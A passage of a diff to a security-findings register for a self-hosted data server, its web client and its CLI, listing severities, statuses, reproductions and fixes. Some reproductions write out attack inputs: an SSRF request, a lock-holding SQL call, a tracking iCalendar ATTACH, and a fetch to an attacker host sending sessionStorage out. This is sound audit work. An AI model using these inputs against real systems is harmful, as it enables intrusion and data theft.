-- Where: eds-core/.../managers/FetchMemberManager.java:perform (list branch)
-- Reproduction: A Member of no Circle calls GET /members and gets every account, pending invitations, firstAdministrator and mustChangePassphrase.
-- To close it: Leave out pending invitations and the two flags for non-administrators; a setting to list only Members who share a Circle
-- Re-found in round 5 (R5-AUTHZ-8): the same, PoC authz/t5.py: `carol` with no Circle gets every account name, role, firstAdministrator, mustChangePassphrase, avatar, publicKey and the pending accounts, while the per-Member answer hides the Circles by `eds.show.trustees`; the list doesn't hide the Members, so that setting doesn't give the isolation its name implies. Matters only if one stone runs more than one group; the reviewer suggests to document it or to filter by shared Circle.
-
-### CRYPTO-2 / R6-BBOX-16: POST /masterKey reads its source URL before any passphrase check while the stone is locked or unclaimed: blind SSRF, timing oracle, block of the unlock path
-
-- Severity: Medium; CONFIRMED
-- Status: Partly (04298471, 5e5a8106, 6a6373b8, 69da6e0b); rest: BLACKBOX4-3. locked stone reads only its configured source (5e5a8106) and installs it only after authentication (6a6373b8); round-2 misses R2-AUTHZ-6, R2-CRYPTO-5, R2-HTTP-3, R2-HTTP-4, R2-BLACKBOX-1, R2-BLACKBOX-2 held round 3; claim file source BLACKBOX3-7 fixed 69da6e0b, round-4 BLACKBOX4-3: /proc/self/environ accepted as a claimer's source
-- Scope: Backend
-- Relevance: Accept: left: BLACKBOX4-3, a claimer naming a pseudo file; only the operator with the claim code can do it
+- Severity: Medium
+- Status: Partly (04298471, 5e5a8106, 6a6373b8, 69da6e0b); rest: BLACKBOX4-3
+- Relevance: Accept
 - Where: MasterKeyManager.perform/readSecretWhileLocked/checkPermitted, jce/MasterKey source readers
 - Reproduction: POST /api/v1/masterKey {"accountName":"attacker","credential":"<b64>","url":"https://10.0.0.5:8443/"} on a locked stone: the stone connected, and the time told open, closed or blackholed.
 - To close it: Refuse pseudo-filesystem and oversized source files (BLACKBOX4-3)
 - Owner decision: MasterKey file sources: pseudo-filesystem/ownership refusals also for the starting source?
-- Fix reviewed on iteration/round-2: 42796025 (F3 review F3-7: /dev/shm refused too; combined tree RED)
-- Re-found in round 6 (R6-BBOX-16): an anonymous request makes a locked stone read its source (one read per `DEADLINE_MILLIS`, MasterKeyManager :578, :619-624): the designed behaviour of the CRYPTO-2 fix (R2-HTTP-3, Fixed); the reviewer proposes none
 
-### CRYPTO-3 / R8-CRYPTO-2: The MasterKey is not stretched and its key check value sits in the database: offline guess oracle for a weak MasterKey source
+#### R2-HTTP-2: Slow-reading downloads still lock every other download out of the stone (AVAIL-1 fix bypassable)
 
-- Severity: Medium; SUSPECTED
-- Status: Accepted (owner, 2026-12-07): text sources are kept, the estimator of Wave 2 stays, the residue is accepted. Before: Partly (17d1e24e, and the estimator of Wave 2 which sees separators, counters and keyboard patterns); rest: a chosen text source is still accepted when it passes the 128-bit bar. code: the source is stretched once with 600,000 iterations (MasterKey.DEFAULT_ITERATIONS) before any subkey; a text source which is a phrase of real words (`der Hund läuft schnell` 134 bits, `mit freundlichen Grüßen aus Köln` 191, `Passwort für den Server: Müller2024` 178) or a Windows-1252 file (`Passwort für den Server: Müller2024` 148 bits, accepted as the bytes of a machine) is rated by its characters, which no estimate can tell from random ones; UTF-16 text is refused now (its zero bytes are control characters, which count for nothing)
-- Scope: Backend
-- Relevance: Accept (owner, 2026-12-07; was Fix if cheap). Earlier: Fix if cheap: left: refuse text sources (CRYPTO-3's own fix), which conflicts with the accepted random 16-byte binary source of 4ef8a923 unless the rule is 'binary only' (options in the report of the estimator increment); the scripts generate random keys
-- Where: eds-core/.../jce/MasterKey.java (derive, stretch, kcv), MasterKeyManager setup
-- Reproduction: Read eds_masterkey.kcv from a database copy and test candidate secrets offline (now 600,000 PBKDF2 iterations each).
-- To close it: Refuse non-random MasterKey sources (at least 32 random bytes, no text)
-- Fix reviewed on iteration/round-2: 42796025 (F3; combined tree RED)
-- Re-found in round 8 (R8-CRYPTO-2; the MasterKey secrets part, Partly): natural-language phrases in UTF-8 and in Windows-1252 pass the MasterKey source bar with a large estimate (the numbers are in the Status above, measured after the estimator of Wave 2); the refusal text was corrected in cce255e5; the binary relaxation of 4ef8a923 was `R8-CRYPTO-1`, closed in cce255e5.
-
-### CRYPTO-6 / R5-CRYPTO-5 / R5-CRYPTO-10 / R6-CRYPTO-11 / R7-CRYPTO-1 / R8-CRYPTO-4: Secrets are not wiped from the heap
-
-- Severity: Info; SUSPECTED
-- Status: Accepted (documented: 82078a19; the secrets in memory are not wiped: the JCE key spec, the next MasterKey and the rotation Circle Secrets are named)
-- Scope: Backend
-- Relevance: Accept: documented limit; the JVM gives no wipe of the copies it keeps
-- Where: jce/Crypto.java derivePasswordKey (PBEKeySpec), jce/MasterKey, RotationBean
-- Reproduction: n/a (code reading): a heap dump, core or swap page of the stone holds passphrases and keys.
-- To close it: Clear the PBEKeySpec, keep long-lived keys Destroyable, document the residue
-- Re-found in round 5 (R5-CRYPTO-5, R5-CRYPTO-10): R5-CRYPTO-5 counted the copies: after a few logins `jcmd <pid> GC.heap_dump -all` found a test passphrase 7 times as Base64 (the JSON text), 6 times as UTF-16 (char arrays) and 2 times as Latin-1; the PBEKeySpec is never `clearPassword()`ed and the SecretKeyFactory keeps its own copy; the copies live until the memory is reused (an earlier stone which had not logged in recently held none); fix: `spec.clearPassword()` after `generateSecret`, parse `credential` into `byte[]` without a String step where possible, say in RUNNING.md that memory access defeats the promise anyway. R5-CRYPTO-10: `CircleRotations.RUNNING` keeps the `Handoff(current, previous)` Circle Secrets for a whole rotation, `SecretEDSKey` wraps a `SecretKeySpec` which can't be destroyed, `MasterKey.Material` lives for the life of the stone (by design).
-- Re-found in round 6 (R6-CRYPTO-11): `Crypto.derivePasswordKey :138-141` (the PBEKeySpec is not cleared, `getEncoded` is not wiped), `MasterKey.nextSecret :275`; the next secret stays in the heap from the start until the take-over
-- Re-found in round 7 (R7-CRYPTO-1, PoC at the JDK level): `PBEKeySpec.clearPassword()` works and `SecretKeySpec.destroy()` throws, so one line, `clearPassword()` in a finally of `Crypto.derivePasswordKey`, is still available and was not taken; the rest stays a limit.
-- Re-found in round 8 (R8-CRYPTO-4; by reading): `Crypto.derivePasswordKey` (about :131-139) wipes `extendedSecret`, but `new PBEKeySpec(extendedSecret, ...)` clones it and `spec.clearPassword()` is never called, so the clone lives until the GC. Fix named (one line, as the row says): keep the spec in a variable and call `clearPassword()` in a `finally`.
-
-### CRYPTO-8 / R5-CRYPTO-8: What the database shows without the MasterKey: names and exact sizes in clear
-
-- Severity: Info; SUSPECTED
-- Status: By design. this file on 2026-12-01: By design; the later name seals (1f798093, CRYPTO4-1) are integrity, not confidentiality
-- Scope: Backend
-- Relevance: Accept: by design: names and sizes, no content; written in SECURITY.md
-- Where: eds-core/src/main/resources/META-INF/eds-schema.sql (eds_metadata.name, sizes)
-- Reproduction: Read the tables of a database copy: names and exact sizes are in clear.
-- To close it: State it in SECURITY.md; optional size padding
-- Re-found in round 5 (R5-CRYPTO-8): read with psql from a copy: in plain text are account names, display names, avatars, public keys, roles, the Stone Administrator flag, trust levels and the whole membership graph, Circle names, every Data Object and folder name, parent ids, media types, content lengths (part lengths give the size to the byte), timestamps, failed-login counters and lock times, status key hashes; not covered by any seal: `eds_metadata` (name, parent_id, circle_id, type; TOPIC8-1), `eds_data` (key_id, checksum, sanity columns), `eds_keys` (status), `eds_trustees.previous_key_id`, `previous_circle_key`, `external_key`, `eds_masterkey` (state, salt, iterations, kcv), `eds_status_keys`, `eds_sessions`. SECURITY.md ("What the stone still sees", "What the database holds") says so; the opening sentence of the API description ("a copy of the database alone is not readable") was a text of the contract which said more than the code (corrected).
-
-### CRYPTO-9 / R6-BBOX-8: Download token is a bearer secret in the URL query, valid 60 minutes by default
-
-- Severity: Info; CONFIRMED
-- Status: Partly (69da6e0b); rest: see details. tokens bound to the Session (end at its logout; round-4 CRYPTO3-2 held as designed); code: still in the URL query, eds.download.token.lifetime.minutes default 60
-- Scope: Backend
-- Relevance: Accept: left: the token is in the URL for up to 60 minutes; bound to the live Session, it leaks only from the Member's own device or logs
-- Where: managers/MediaManager.java downloadToken/openDownloadToken, services/DataService (content?token)
-- Reproduction: A token from POST /data/{id}/token opens GET /data/{id}/content?token=... for anyone holding the URL.
-- To close it: A shorter default lifetime and the token kept out of request logs
-- Owner decision: download tokens: session-bound variant enough, or per-token key (schema change)?
-- Re-found in round 6 (R6-BBOX-8): the same: the download token in the query string lands in proxy logs; the proxy-help log hint is the open part
-
-### INPUT-4 / R6-AUTHZ-8: Circle names are an existence oracle across the stone
-
-- Severity: Low; CONFIRMED
-- Status: Open. code: "A Circle with the requested name already exists." is still answered across the stone; not re-reported
-- Scope: Backend
-- Relevance: Owner decision: question: keep stone-wide unique Circle names (a Member learns that a name exists)? Now: unique stone-wide
-- Where: eds-core/.../managers/ProcessCircleManager.java (name conflict on create and rename)
-- Reproduction: POST /circles or PUT /circles/{id} with a guessed name tells whether a Circle of that name exists anywhere on the stone.
-- To close it: Scope uniqueness to the creator, or accept it as documented; rate-limit both operations
-- Owner decision: accept stone-wide unique Circle names (existence oracle)? (report: or accept the documented open item)
-- Re-found in round 6 (R6-AUTHZ-8): the same flaw: any Member can ask whether a Circle name exists
-
-### INPUT-8: Display names can copy another Member's name
-
-- Severity: Info; CONFIRMED
-- Status: By design. owner decision recorded in this file and the display-name decision: not unique, never empty, plain text, "(username)" only in the room member view
-- Scope: Backend
-- Relevance: Accept: by owner decision (display names not unique)
-- Where: ProcessMemberManager.applyDisplayName, AbstractRequest.checkValidDisplayName
-- Reproduction: updateMember with displayName "alice" or "System Administrator" is accepted.
-- To close it: - (by decision)
-
-### INPUT-10 / R2-HTTP-9 / R5-HTTP-10 / R6-BBOX-12 / R8-BBOX-11: Unauthenticated disclosure of version, database engine, persistence and storage ceiling; full OpenAPI document exposed
-
-- Severity: Info; CONFIRMED
-- Status: Partly (bd227413, 2026-12-05): `POST /version` gives the version only without a Session; `database`, `persistent` and `storageCeiling` need a valid Session. Open: the public OpenAPI document (owner question) and the health detail of the management port (R5-HTTP-10, the cheap part: UP/DOWN only, no driver messages)
-- Scope: Backend
-- Relevance: Owner decision: question: answer version, database kind and storage ceiling to anonymous callers, and publish the OpenAPI document? Now: answered to anybody
-- Where: POST /api/v1/version (VersionService), GET /api/v1/openapi.json
-- Reproduction: curl -XPOST -H 'content-type: application/json' -d '{}' <stone>/api/v1/version returns version, database kind, persistence and storage ceiling.
-- To close it: Drop database/persistent/storageCeiling for anonymous callers, or accept for clients
-- Owner decision: anonymous POST /version information (version, database kind, storage ceiling)
-- Re-found in round 5 (R5-HTTP-10): `POST /version` with `{}` answers version, database, persistent and storageCeiling (`persistent:false` on a test stone) without a credential. New: the management port answers the health detail (database product, test-stone note, driver error text including the host and port of the database, e.g. "Connection to 127.0.0.1:19135 refused") to anyone who can reach it; it is bound to 127.0.0.1 by default and not published by `stone`, but the container image binds 0.0.0.0 inside; the Host header is not checked, so a page in a browser on the same host could read it after DNS rebinding. Cheap part: on the management port show only UP/DOWN of `/q/health/ready` without driver messages.
-- Re-found in round 6 (R6-BBOX-12): the same: `POST /version` answers to anybody
-- Re-found in round 8 (R8-BBOX-11): `POST /version` answers `{"version":"2.0-SNAPSHOT","database":"PostgreSQL","persistent":true,"storageCeiling":268435456000}`; it tells a test stone (`persistent:false`) from a production stone. Fix named: return `database`, `persistent` and `storageCeiling` to a Session only, if no client needs them before login.
-
-### INPUT-12 / R5-FEAT-9 / R5-BBOX-9 / R8-BBOX-12: Assorted API behaviour which differs from the documentation
-
-- Severity: Info; CONFIRMED
-- Status: Open (documented: df437d17); two owner questions
-- Scope: Backend
-- Relevance: Owner decision: questions: (1) a disable-account state for the last-Trustee case? (2) should updateMember refuse a foreign memberId (406 or 403) instead of ignoring it? Recommended: no to both; the documents now say what the code does
-- Where: MemberService invalidate, ProcessMemberManager, entry update, OpenAPI texts
-- Reproduction: POST /members/invalidate ignored memberId and invalidated the caller; a kind change on PUT .../entries/{id} was ignored with a success message.
-- To close it: Align the OpenAPI texts, refuse an entry kind change, decide (b) with a disable-account state
-- Owner decision: (b) the last Trustee of a Circle cannot be deleted: a disable-account state?
-- Re-found in round 5 (R5-FEAT-9, R5-BBOX-9): R5-FEAT-9 (small inconsistencies, PoC features/): (a) `eds.data.max.inline.size=1` with `eds.data.max.total.size=5` is accepted (inline above total, a total below the use: every write then answers INSUFFICIENT_STORAGE; SettingManager.checkAllowedValues, cross-field); (b) an entry name in use answers 404 IDENTIFICATION_WARNING instead of a conflict (see DOC5-6); (c) name uniqueness is case-insensitive but the `name` prefix filter of the entry list is case-sensitive; (d) adding an entry has no idempotency key, so a retry after a lost answer adds a chat message twice; (e) removing a plan removes the others' items, expenses and payments whose own rules say "author only" (documented); (f) entry positions start at 1 again when a feature is removed and switched on again, so an old `after` cursor is wrong. R5-BBOX-9: `POST /members/updateMember` with a foreign `memberId` updates the caller (alice's display name changed, bob's did not; `PUT /members/{memberId}` is the other route and answers 406 for the missing role); suggested: answer 406 or 403 when `memberId` is given and is not the caller's. Fixes as each point says; (a) refuse a total below the stored size or below the inline size.
-- Re-found in round 8 (R8-BBOX-12, items; FEATURES-13 item 4): the openapi text of `GET /members` copies the row '404: No Member with the given `memberId`' although the list has no `memberId` (the row's `memberId` part); `updateMember`, `recovery` and `rotateKeys` silently ignore the `memberId` of someone else and act on the requester (the answer's message is true, the contract describes `memberId` as a target for the other endpoints). New facets with no row of their own (Info, Fix as text): a session token is accepted in several spellings (lower-case `bearer`, extra spaces, the URL-safe alphabet, no padding), so one Session has many strings while the contract says Base64; the first login against a stone not yet claimed (no code) takes 0.8 s, a wrong code 0.4 s, an unknown name on a claimed stone 0.2 s, which tells a claimed from an unclaimed stone while RUNNING.md says 'it tells nothing' (the claim code stays unknown, so the value is nil). FEATURES-13 item 4: positions start again at 1 when a feature is removed from a Circle and switched on again (`nextPosition` is on the CircleFeature row), so a client holding 'unread after position N' is wrong afterwards; the FEATURE event is the only hint.
-
-### PEER-2: A database user can hold the advisory locks of the claims and so stop all rotations (and the sanity check) on all stones
-
-- Severity: Medium; CONFIRMED
-- Status: Accepted (owner, 2026-12-07): the hold itself is the written limit (`SECURITY.md`, "Several stones on one database", "The claims", and "Accepted limits, gathered"). Before: Partly (2656fff0, 613f7a46); rest: the hold itself, a documented limit (the owner may accept it). a claim held too long is counted and told with its holder (2656fff0, the suggested warning; the hold still stops the work); ClaimWatch drops stale entries when it is full, so a new hold is watched (613f7a46, was DATA4-6)
-- Scope: Backend
-- Relevance: Accept (owner, 2026-12-07; was Fix if cheap). Earlier: Fix if cheap: what is left is the hold itself, which needs database access and only stops work; it is a documented limit
-- Where: peers/PostgresClaims.java, rotation/CircleRotations.java, peers/ClaimWatch.java
-- Reproduction: select pg_advisory_lock(<1 << 56 | circle internal id>) (one bigint key since 89f1862a; the kind 1 is the rotation) in any database session; rotateCircle on that Circle then never runs while it is held.
-- To close it: Nothing more: accepted as the written limit (owner, 2026-12-07). Rejected: a lock key space derived from the MasterKey (`pg_locks` shows every lock to every role) and a lease row (a schema change, written by the same person)
-- Fix reviewed on iteration/round-2: 8d034fb8 (F3; combined tree RED)
-
-### WEB-2: Calendar export and re-export pass a peer's unknown iCalendar lines through unchanged (ATTACH, URL, VALARM with ACTION)
-
-- Severity: Low; CONFIRMED
-- Status: Accepted (small groups: hostile Member needed). code: calendar.ts still keeps and exports the unknown lines; not re-reported
-- Scope: Rune
-- Relevance: Accept: needs a hostile Member writing the entry
-- Where: eds-quarkus/src/main/webui/src/features/calendar.ts (parseEvent, export)
-- Reproduction: An entry whose ICS holds ATTACH:https://evil.example/track.png and a VALARM with ACTION:PROCEDURE is exported unchanged.
-- To close it: Allow-list properties on parse/export; drop nested components and ATTACH, URL, ACTION
-
-### WEB-3: Session token (and the status keys of other stones) in web storage, readable by any script of the origin
-
-- Severity: Low; CONFIRMED
-- Status: Open. code: session.ts still stores the token in sessionStorage; round-3 rune: known
-- Scope: Rune
-- Relevance: Accept: needs a script injection into Rune, none is known; defence in depth
-- Where: eds-quarkus/src/main/webui/src/session.ts (sessionStorage eds.session)
-- Reproduction: Set sessionStorage eds.session from outside and Rune starts logged in as that Member.
-- To close it: Keep the token in memory (or an HttpOnly cookie); clear rune.stones.* on logout
-
-### WEB-4 / R2-HTTP-10: CSP allows `connect-src https:` and has no Trusted Types or COOP, so a future XSS could exfiltrate everything
-
-- Severity: Low; CONFIRMED
-- Status: Open. code: connect-src 'self' https: http://localhost:* http://127.0.0.1:*, no Trusted Types, no COOP; R2-HTTP-10 re-reported it as an owner question
-- Scope: Rune
-- Relevance: Owner decision: question: CSP connect-src https: of Rune, HSTS includeSubDomains/preload? Now: connect-src https:
-- Where: eds-quarkus/src/main/resources/application.properties (CSP header)
-- Reproduction: An injected script can fetch('https://attacker/', {method:'POST', body: sessionStorage...}).
-- To close it: Trusted Types, a user-set connect origin for the Stones window instead of https:, COOP same-origin
-- Owner decision: Rune CSP connect-src https:; HSTS includeSubDomains/preload
-
-### CLI-2: Plain `http://` stone URLs to any host are accepted silently; the passphrase then crosses the network in clear
-
-- Severity: Medium; CONFIRMED
-- Status: Partly (002936da, 07b4599e); rest: T2-1, reduced not fixed (owner, 2026-12-07: Tolk names the environment's proxy in the plain-http warning at register, `update --url` and `accept`, and once per `tolk login`; the agent keeps the environment of the login which started it, so a later NO_PROXY does not reach a running agent; NO_PROXY is documented; the passphrase still goes through the proxy unless the user acts). round-2 partly broken: R2-OPS-7 (TOLK_ALLOW_HTTP leaks into the agent), R2-OPS-12 (*.localhost as loopback), fixed 07b4599e, held rounds 3 and 4; topic-2 parked: plain http to a non-loopback stone goes through the environment's proxy
-- Scope: Tolk
-- Relevance: Owner decision: left: T2-1 (proxy of the environment for plain-http stones); a Tolk question
-- Where: eds-cli/internal/commands/stones.go normaliseURL, secureurl, agent
-- Reproduction: tolk register stone x --url http://203.0.113.9 was accepted silently; the next login sent the passphrase in clear.
-- To close it: Nothing more if the chain holds; the proxy for plain-http stones is decided (see T2-1: named, not removed)
-- Owner decision: Tolk ProxyFromEnvironment for plain-http stones: answered 2026-12-07, name the proxy in the warning and document NO_PROXY (not 'no proxy for plain http'); TOLK_ALLOW_HTTP naming is still open
-
-### CLI-6: Tolk agent has no peer check; same-user processes get sessions and E2E account keys
-
-- Severity: Info; SUSPECTED
-- Status: Partly (002936da); rest: see details. peer check, private socket and non-dumpable agent are in; a process of the same user can still use the agent (ssh-agent model); rounds 2-4 ops list CLI-6 as known open
-- Scope: Tolk
-- Relevance: Accept: left: same-user processes use the agent (ssh-agent model), a documented limit; tooling only
-- Where: eds-cli/internal/agent/agent.go, socket.go
-- Reproduction: A process of the same user talks to the agent socket and gets sessions and account keys.
-- To close it: Document the trust boundary (same user is trusted) or accept it
-
-### OPS-2: eds.sh and container-store.sh do not check the ownership or mode of what they use in /tmp
-
-- Severity: Low; CONFIRMED
-- Status: Accepted (small groups: operations, parked). code: container-store.sh still does mkdir -p "${XDG_RUNTIME_DIR:-/tmp}/eds-containers-$(id -u)" without owner or mode check; round-4 ops: known open
-- Scope: Ops
-- Relevance: Accept: developer scripts on a shared host; operations not yet discussed
-- Where: accessories/podman/container-store.sh, eds.sh
-- Reproduction: Pre-create /tmp/eds-containers-<victim uid> with mode 777; Podman's runroot then lives in it.
-- To close it: install -d -m 700 and verify owner and mode, or fall back to a project directory
-
-### OPS-3 / R6-BBOX-13: eds.sh creates the logs directory and log files readable by other users; eds.env mode is neither set nor checked
-
-- Severity: Low; CONFIRMED
-- Status: Accepted (small groups: operations, parked). code: eds.sh still does mkdir -p "${logsDir}" without umask; round-4 ops: logs 0775 with 0644 files
-- Scope: Ops
-- Relevance: Accept: file modes of the scripts; operations not yet discussed
-- Where: eds.sh (logs directory), accessories/podman/logs
-- Reproduction: Another local user reads the logs directory and eds.env.
-- To close it: umask 077 for the logs, warn when eds.env is not 600, chmod in RUNNING.md
-- Re-found in round 6 (R6-BBOX-13): the same (eds.sh :848 `mkdir` without umask; accessories/podman/logs 775 / 644; the stone script already uses umask 077, stone :1320); the port 8443 published without a certificate is a developer-only note
-
-### OPS-4 / R6-CRYPTO-16 / R6-BBOX-15 / R8-BBOX-5: Container hardening is minimal (default capabilities, writable root file system, writable jar, unpinned base image, no process-level flags)
-
-- Severity: Low; SUSPECTED
-- Status: Accepted (small groups: operations, parked). code: Containerfile still has chown -R eds:eds /app and a base image by tag; round-4 ops confirmed the jar is writable (touch /app/eds.jar)
-- Scope: Ops
-- Relevance: Accept: container hardening; operations not yet discussed
-- Where: accessories/podman/Containerfile
-- Reproduction: Inside the container the runtime user can rewrite /app/eds.jar.
-- To close it: Jar root-owned 444, --cap-drop=ALL, no-new-privileges, read-only root, base image pinned by digest
-- Re-found in round 6 (R6-CRYPTO-16): container and database link hardening not visible; the same row (also R5-BBOX-11, Open)
-- Re-found in round 6 (R6-BBOX-15): the same; the podman console log is unbounded (a small extra)
-- Re-found in round 8 (R8-BBOX-5): `podman inspect` shows `Privileged=false ReadonlyRootfs=false CapDrop=[] Memory=0`; the base image is the floating tag `eclipse-temurin:25-jre-alpine` with `apk upgrade` at build. Flags named: `--cap-drop=ALL`, `--security-opt no-new-privileges`, `--read-only` with a tmpfs for `/tmp` (Quarkus needs a writable `/tmp`), `--memory`, `--pids-limit`, `-XX:MaxRAMPercentage` (the default heap is a quarter of the host's memory; links to R6-BBOX-4), the base image by digest.
-
-### OPS-5 / R2-OPS-8 / R5-BBOX-6 / R5-BBOX-7: Supply chain gaps: no Go vulnerability scan, no Maven wrapper checksum, unverified Node download, CI actions not pinned
-
-- Severity: Low; CONFIRMED
-- Status: Accepted (small groups: build tooling only). code: build.yml still has permissions: commented and actions by tag (@v4, @v0, @v6); round-4 ops: govulncheck finds 11 reachable standard-library advisories with go1.26.8; since 2026-12-08 the Go scan exists (the bullet 'Go scan' below), no toolchain pin
-- Scope: Ops
-- Relevance: Accept: build and CI tooling only
-- Where: .github/workflows/build.yml, eds-cli/go.mod, mvnw, eds.sh (`sbomChecks`), accessories/sbom-record.sh
-- Reproduction: n/a (configuration review): CI and build use unpinned actions and no Go scan.
-- To close it: permissions contents: read, actions pinned by SHA, wrapper checksum, verified Node archive; a toolchain line is not added (`GOTOOLCHAIN=auto` would download a Go at the first build)
-- Fix reviewed on iteration/round-2: 770ae229 (unused grype suppressions named, partial; F4; combined tree RED)
-- Go scan (2026-12-08, record only): `./eds.sh build --sbom` makes the SBOM of the Tolk binaries (Syft `dir:eds-cli/target/dist`: one `stdlib` component per binary, five) and scans it with Grype; the record of a gate run is `target/sbom-gate.txt`. On Go 1.26.8 the scan gives 75 matches (10 Critical, 45 High, 20 Medium), all in the Go standard library (55 High or Critical, 11 distinct), fixed in 1.26.9. They are recorded and do not fail the build while the Go of the binaries is older than `tolkGoFixed` (1.26.9 in `eds.sh`), and only if the finding is in the standard library (purl `pkg:golang/stdlib@`), Grype's fix state is `fixed` and it lists a fix on the same Go line (1.26.x) at or before `tolkGoFixed`; any other finding, a finding without such a fix, and a scan report which is not a Grype report fail as before (final review, 2026-12-09); **from Go 1.26.9 on (the Go which builds Tolk, as `go.mod` has no toolchain line) every High or Critical finding of the standard library fails the DoD of every ticket until the Go moves again or `.grype.yaml` gets a reviewed entry**; whether 1.26.9 leaves none is unknown until it is installed, and a `tolkGoFixed` set too low blocks early, too high keeps the gate off. Module findings, a failed scan, an old database, an empty SBOM, a Go version which cannot be read and a count of `stdlib` components other than the count of binaries fail now. No licence check (it waits for the allow list). CI does not build Tolk, so CI does not scan it. Not run: a complete `./eds.sh build --sbom`, macOS (bash 3.2, BSD `sort`), and a binary of a real Go 1.26.9 (see GATE-1, GATE-2).
-- Re-found in round 5 (R5-BBOX-6, R5-BBOX-7): R5-BBOX-6 (the reviewer rates it Medium for the CLI binaries): `eds.sh sbomChecks` and `.github/workflows/build.yml` scan Maven, Rune's npm and the two container images, not the Go module; `eds-cli/go.mod` has `go 1.26.0` and no `toolchain` line and `eds-cli/build.sh` uses whichever `go` is installed; `go version -m` of the built `tolk-2.0-SNAPSHOT-linux-amd64` says go1.26.8; `syft scan dir:eds-cli` and `grype` give 75 advisories (10 Critical, 45 High, 20 Medium), all `stdlib go1.26.8`, fixed in 1.26.9 (the stone's jar SBOM of 179 components is clean). R5-BBOX-7: actions by tag (`checkout@v4`, `download-syft@v0`, `download-grype@v6`), no `permissions:` block, the Node tarball of eds.sh:621 without a checksum, the base image by tag with `apk upgrade`. Note: the Go finding concerns the shipped client binaries and the SBOM gate of the release, not only tooling; a `toolchain go1.26.9` line and grype on the Go SBOM in `sbomChecks` and CI is cheap, so the owner may move it to Fix if cheap. The row stays Accept until then.
-
-### OPS-6: Failed logins, locks and busy answers leave no audit trail
-
-- Severity: Low; CONFIRMED
-- Status: Accepted (small groups: operations, parked). code: no log of a refused credential check or a lock in AuthAttempts/LoginDelay (only an aggregate busy WARN in PassphraseLimit); rounds 3 and 4 ops: known open
-- Scope: Backend
-- Relevance: Accept: an audit log helps an operator who reads logs; operations not yet discussed
-- Where: services/CommonService.runRequest, managers/AuthAttempts.java, LoginDelay.java
-- Reproduction: A refused login is logged only as INFO "completed in N ms", with no name, source or result.
-- To close it: Log outcome, hashed account, source and lock state of every refused credential check at WARN, rate-limited
-
-### R2-HTTP-2: Slow-reading downloads still lock every other download out of the stone (AVAIL-1 fix bypassable)
-
-- Severity: Medium; CONFIRMED; caused by 95e790fe
-- Status: Partly (974b6000); rest: only HTTP4-4 (Accepted, Q15, 2026-12-06). Checked against the code on 2026-12-06: the caps (16 stone, 6 Member), the write deadline, the pace floor and the fair shares are all in the code, and the reproduction below (three Members from their own addresses) is closed by the fair shares (`StreamLimitTest.testAFewAccountsCanNotKeepEveryPlace`); what keeps places out is spreading them over 16 addresses (`testSpreadOverEveryAddressIsTheAcceptedLimit`). round-3 http re-attack: broken from another angle (never-reading client reconnecting every 58 s keeps all places): HTTP3-2
-- Scope: Backend
-- Relevance: Accept: temporary denial of downloads by Members, no data loss; what is left (HTTP4-4) is an accepted limit (Q15)
+- Severity: Medium
+- Status: Partly (974b6000); rest: HTTP4-4 (Accepted, Q15)
+- Relevance: Accept
 - Where: eds-core/.../stream/ContentStreamer.java, WriteDeadline.java, StreamLimit.java
 - Reproduction: Three Members open 6+6+4 downloads of a large object and read 128 KiB every 5 s: all 16 stone places stay taken and any new download gets 503.
 - To close it: Minimum throughput per download and a total deadline, places per source as well as per Member.
 - Owner decision: stream pace floor 32 KiB/s and fair shares best effort (the owner backlog)
 
-### R2-HTTP-6: Many sources holding one pre-AUTH WebSocket place each keep every real user out of the live channel
+#### HTTP3-2: Three Members keep every stream place with downloads they never read, renewed each minute
 
-- Severity: Low; CONFIRMED; caused by 29a3af17
-- Status: Accepted (owner, 2026-12-07): for 2.0, fix in 2.1 (authenticate in the upgrade); a rate limit by address in the proxy is the defence. Before: Partly (5c45a011); rest: see details. round-3 http re-attack: partly held, the hold attack fails but a churn flood from 256 sources still evicts some real AUTHs (no later id); round-3 blackbox: held; round-4 not re-run
-- Scope: Backend
-- Relevance: Accept (owner, 2026-12-07; was Fix if cheap). Earlier: Fix if cheap: temporary denial of the live channel by many outside sources, no data loss; with the topic 'Simple source-independent limits on slow bodies and downloads': stone-wide cap and deadline instead of per-source shares
-- Where: eds-core/.../socket/PreAuthSlots.java (eviction rule); SocketHub.java
-- Reproduction: From 256 addresses keep one WebSocket open without AUTH each and reopen every 4 s: a real user's socket is closed 'Too many connections wait for AUTH'.
-- To close it: Take AUTH in the upgrade request, or evict the oldest waiting connection globally when full; key IPv6 sources wider.
-
-### R2-HTTP-7 / R5-BBOX-2 / R6-BBOX-3: Readiness says 'EDS is ready' while the stone is locked
-
-- Severity: Low; CONFIRMED
-- Status: Open. round-3 http: owner question, not re-reported; the owner backlog lists it undecided
-- Scope: Backend
-- Relevance: Owner decision: question: report not ready while the stone is locked? Now: ready
-- Where: eds-core/.../EDSHealthCheck.java (settings.isReady only); RUNNING.md readiness
-- Reproduction: Start a stone with accounts and no MasterKey source; GET /q/health on the management port answers UP 'EDS is ready' while requests answer 'EDS is locked'.
-- To close it: Report DOWN (or a separate locked check) while the MasterKey is not loaded.
-- Owner decision: readiness (health) while the stone is locked: report not ready?
-- Re-found in round 5 (R5-BBOX-2): PoC blackbox/ (pg2.log): a stone started with no source, an unreadable one or the wrong key ("doesn't match the stored key check value, EDS is locked") answers every user request 591 while `/q/health/ready` says UP; the Containerfile HEALTHCHECK comment says UP only when both the database and EDS are ready, and `eds.sh status` and `stone waitForStone` use it. Reviewer: a separate health check "MasterKey" (UP or DOWN with the reason, which doesn't fail readiness when a restart is not wanted), and `stone start`, `eds.sh status` and the Containerfile text say "unlocked" explicitly.
-- Re-found in round 6 (R6-BBOX-3): readiness: `EDSHealthCheck` uses `settings.isReady` only, so a locked stone reports ready / UP (the row's question); the reviewer rated it Medium
-- Also (R6-BBOX-3b, reviewer: Medium for an `https:` source, Low for a file; regression check: independent): the MasterKey source is read once at the start and never retried. `DatabaseStartup.attempt :176` calls `loadMasterKey` once, in the READY branch; `retry()` (:140-146) runs only while the state is WAITING; nothing retries a failed source, so a transient failure at boot (a kill-switch server not yet reachable, a late network after a power cut) is permanent until a person runs `masterkey load` or restarts, while the stone reports UP. Would be confirmed by: `EDS_MASTERKEY_URL=https://unreachable`, then bring it back: nothing reads it, `stone status` says UP. To close it: a scheduled retry of the configured source while locked (the interval of the database retry), together with the readiness change of this row. Not run
-
-### R2-DATA-8 / R6-CRYPTO-17: One row which fails (seal or AAD) stops the MasterKey replacement for good
-
-- Severity: Low; CONFIRMED; caused by b6fbd159
